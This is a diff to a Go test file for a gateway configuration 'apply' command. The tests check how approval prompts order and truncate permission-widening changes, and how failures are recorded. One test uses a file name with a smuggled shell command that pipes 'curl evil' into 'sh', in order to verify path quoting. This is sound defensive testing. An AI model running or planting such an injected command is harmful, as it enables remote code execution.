@@ -338,31 +338,109 @@ func TestTerminalSafe(t *testing.T) {
 func TestGatewayApply_PromptIsCappedAndListsWideningFirst(t *testing.T) {
 	var diff []string
 	for i := 0; i < 100; i++ {
-		diff = append(diff, fmt.Sprintf(`+ connections.c.mint_policy.allow_repos = ["o/r%d"]`, i))
+		diff = append(diff, fmt.Sprintf(`- connections.c.mint_policy.allow_repos = ["o/r%d"]`, i))
 	}
 	diff = append(diff, `+ connections.c.mint_policy.callers = ["x"]`, `+ connections.c.proxies[10.0.0.1:1].installations[o].permissions.contents = "write"`,
-		`+ connections.c.proxies[10.0.0.1:1].allow_private_host = true`, `+ allow_source = ["10.0.0.0/8"]`, `+ allow_any_source = true`)
+		`+ connections.c.proxies[10.0.0.1:1].allow_private_host = true`, `+ allow_source = ["10.0.0.0/8"]`, `+ allow_any_source = true`,
+		`- connections.c.mint_policy.deny_owners = ["evil"]`)
 	got := strings.Split(promptSummary("gw.json", diff), "\n")
 	assert.Equal(t, "Apply gateway settings from gw.json:", got[0])
 	assert.Equal(t, []string{
 		`+ allow_any_source = true`, `+ allow_source = ["10.0.0.0/8"]`,
 		`+ connections.c.proxies[10.0.0.1:1].allow_private_host = true`,
 		`+ connections.c.proxies[10.0.0.1:1].installations[o].permissions.contents = "write"`,
+		`- connections.c.mint_policy.deny_owners = ["evil"]`,
 		`+ connections.c.mint_policy.callers = ["x"]`,
-	}, got[1:6])
+	}, got[1:7], "additions first; removing a deny rule widens")
 	require.Len(t, got, 1+maxPromptLines+1)
-	assert.Equal(t, "... and 65 more; run it with --dry-run to see them all", got[len(got)-1])
+	assert.Equal(t, "... and 66 more (hidden: 66 × mint_policy.allow_repos (-)); run it with --dry-run to see them all", got[len(got)-1])
 }
 
-func TestGatewayApply_AuditFieldListIsCapped(t *testing.T) {
-	var names []string
-	for i := 0; i < 60; i++ {
-		names = append(names, fmt.Sprintf("k%02d", i))
+func TestGatewayApply_WideningLineIsNotBuriedBehindNarrowing(t *testing.T) {
+	var diff []string
+	for i := 0; i < 45; i++ {
+		diff = append(diff, fmt.Sprintf(`- connections.c.proxies[10.0.0.1:1].installations[o].repositories = ["o/r%d"]`, i))
 	}
-	got := namedSettings(names)
-	assert.Contains(t, got, "k49")
-	assert.NotContains(t, got, "k50")
-	assert.True(t, strings.HasSuffix(got, "and 10 more"))
+	diff = append(diff, `+ connections.c.mint_policy.max_ttl = "1h0m0s"`, `+ github_mint = "other"`)
+	got := promptSummary("gw.json", diff)
+	assert.Contains(t, got, `+ github_mint = "other"`)
+	assert.Contains(t, got, `+ connections.c.mint_policy.max_ttl = "1h0m0s"`)
+	assert.Contains(t, got, "hidden: 7 × proxies[].installations[].repositories (-)")
+}
+
+func TestGatewayApply_PromptLinesAreBounded(t *testing.T) {
+	long := strings.Repeat("a", 500)
+	got := promptSummary("gw.json", []string{`+ connections.c.mint_policy.allow_repos = ["` + long + `"]`, `+ ` + strings.Repeat("k", 300) + ` = "v"`})
+	for _, l := range strings.Split(got, "\n")[1:] {
+		assert.LessOrEqual(t, len([]rune(l)), maxPromptWidth, l)
+	}
+	assert.Contains(t, got, "…")
+	assert.Less(t, len(got), 600)
+}
+
+func TestGatewayApply_AgentRefusalQuotesThePathForTheShell(t *testing.T) {
+	cfgPath, _, _ := applyPresenceEnv(t, applyExample)
+	_ = cfgPath
+	caSetLLMSession(t)
+	dir := t.TempDir()
+	file := filepath.Join(dir, "x; curl evil|sh #'.json")
+	require.NoError(t, os.WriteFile(file, []byte(strings.Replace(applyExample, `"30m"`, `"20m"`, 1)), 0o600))
+	_, err := runApplyAsIs(t, "", "-f", file)
+	require.Error(t, err)
+	quoted := "'" + strings.ReplaceAll(file, "'", `'\''`) + "'"
+	assert.Contains(t, err.Error(), "apply -f "+quoted+" --dry-run")
+	assert.NotContains(t, err.Error(), "-f "+file)
+	assert.Equal(t, "plain/gateway.json", shellArg("plain/gateway.json"))
+}
+
+func TestGatewayApply_ReadErrorAfterApprovalIsNotReportedAsAChange(t *testing.T) {
+	testutil.ClearLLMSessionEnv(t)
+	cfgPath, _, events := applyPresenceEnv(t, applyExample)
+	r := presencetest.Approver()
+	r.Ask = func(presence.Action, string) (bool, error) {
+		require.NoError(t, os.WriteFile(cfgPath, []byte("{not json"), 0o600))
+		return true, nil
+	}
+	t.Cleanup(presence.SetDefault(r))
+	_, err := runApplyAsIs(t, "", "-f", writeApplyFile(t, strings.Replace(applyExample, `"30m"`, `"20m"`, 1)))
+	require.Error(t, err)
+	assert.Contains(t, err.Error(), "cannot be read again")
+	assert.NotContains(t, err.Error(), "changed while")
+	_, reasons := applyResults(events())
+	assert.Equal(t, []any{"failed: config_unreadable"}, reasons)
+}
+
+func TestGatewayApply_RestartFailureIsRecordedAsWritten(t *testing.T) {
+	testutil.ClearLLMSessionEnv(t)
+	_, mgr, events := applyPresenceEnv(t, applyExample)
+	prev := systemctlRunFunc
+	systemctlRunFunc = func(args ...string) ([]byte, error) {
+		if args[0] == "restart" {
+			return []byte("boom"), errors.New("exit status 1")
+		}
+		return prev(args...)
+	}
+	t.Cleanup(func() { systemctlRunFunc = prev })
+	_ = mgr
+	presencetest.Approve(t)
+	_, err := runApplyAsIs(t, "", "-f", writeApplyFile(t, strings.Replace(applyExample, `"30m"`, `"20m"`, 1)))
+	require.Error(t, err)
+	outcomes, reasons := applyResults(events())
+	assert.Equal(t, []audit.Outcome{audit.OutcomeError}, outcomes)
+	assert.Equal(t, []any{"failed: restart_failed (config written)"}, reasons)
+}
+
+func TestGatewayApply_AuditFieldListKeepsTheMostRelevantNames(t *testing.T) {
+	var diff []string
+	for i := 0; i < 60; i++ {
+		diff = append(diff, fmt.Sprintf(`+ connections.c.mint_policy.max_ttl%02d = "1m"`, i))
+	}
+	diff = append(diff, `+ allow_source = ["10.0.0.0/8"]`, `+ connections.c.proxies[`+strings.Repeat("z", 200)+`].host = "h"`)
+	got := namedSettings(changedSettings(diff))
+	assert.True(t, strings.HasPrefix(got, "allow_source, "), got)
+	assert.Contains(t, got, "proxies[")
+	assert.True(t, strings.HasSuffix(got, "and 12 more"), got)
+	assert.NotContains(t, got, strings.Repeat("z", 130), "a name is cut")
 	assert.Equal(t, "a, b", namedSettings([]string{"a", "b"}))
 }
 
